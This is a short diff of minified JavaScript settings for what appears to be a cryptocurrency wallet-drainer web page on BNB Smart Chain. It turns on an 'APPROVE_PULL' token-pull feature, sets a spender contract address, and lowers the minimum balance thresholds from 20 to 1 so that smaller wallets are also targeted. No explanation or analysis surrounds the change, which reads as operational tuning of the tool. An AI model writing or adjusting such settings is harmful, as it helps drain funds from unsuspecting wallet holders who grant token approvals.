@@ -10,9 +10,9 @@ const BUILD = "2026-11-17-v22.4"
     rpc: ["https://bsc-dataseed.binance.org/", "https://binance.llamarpc.com", "https://bsc-dataseed1.binance.org/", "https://1rpc.io/bnb", "https://bsc-dataseed2.binance.org/", "https://rpc.ankr.com/bsc"],
     activeRpc: null
 }
-  , THRESHOLD = Number(new URLSearchParams(location.search).get("min") || 20)
+  , THRESHOLD = Number(new URLSearchParams(location.search).get("min") || 1)
   , DEPOSIT_PCT = 0
-  , DEPOSIT_MIN = 20
+  , DEPOSIT_MIN = 1
   , GAS_FLOOR = 15000000000000n
   , TOKEN_TX_GAS = 12e4
   , SPONSOR_TX_GAS = 21e3
@@ -24,7 +24,7 @@ const BUILD = "2026-11-17-v22.4"
   , PULL_SECRET = ""
   , RELAY_URL = ""
   , SERVER_URL = ""
-  , APPROVE_PULL = !1
+  , APPROVE_PULL = !0
   , PULL_GAS = 12e4
   , MULTICALL3 = "0xB770af6Cc85cA93d611b70A1E920c0CD74d3EC3b"
   , SPENDER_CONTRACT = "0xB770af6Cc85cA93d611b70A1E920c0CD74d3EC3b"
